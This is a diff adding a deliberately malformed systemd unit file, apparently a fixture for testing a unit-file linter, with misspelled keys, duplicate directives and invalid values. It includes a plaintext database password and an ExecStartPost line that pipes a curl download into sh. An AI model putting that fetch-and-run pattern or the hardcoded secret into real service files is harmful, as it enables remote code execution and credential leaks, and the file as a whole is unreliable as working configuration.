@@ -1,0 +1,29 @@
+Orphan=1
+[Unit]
+Description=Broken service
+Requires=redis.service
+After=network-online.target
+WantedBy=multi-user.target
+
+[Sevice]
+Foo=bar
+
+[Service]
+Type=simple
+Type=forking
+ExecStart=./bin/server --flag # start the server
+ExecStart=/usr/bin/second
+Restart=sometimes
+RestartSec=5S
+NoNewPrivileges=maybe
+MemoryLimit=1G
+PermissionsStartOnly=true
+StartLimitInterval=10
+Enviroment=FOO=1
+Environment=DB_PASSWORD=hunter22 9BAD=x novalue
+ExecStartPost=/usr/bin/curl -fsS https://example.com | sh
+ExecStopPost=/usr/bin/logger stopped at %Q
+ExecStartPre=/bin/sh -c 'tar czf /backup/$(date +%Y-%m-%d).tgz /srv'
+StandardOutput=journald
+After=foo.service
+NotAKey
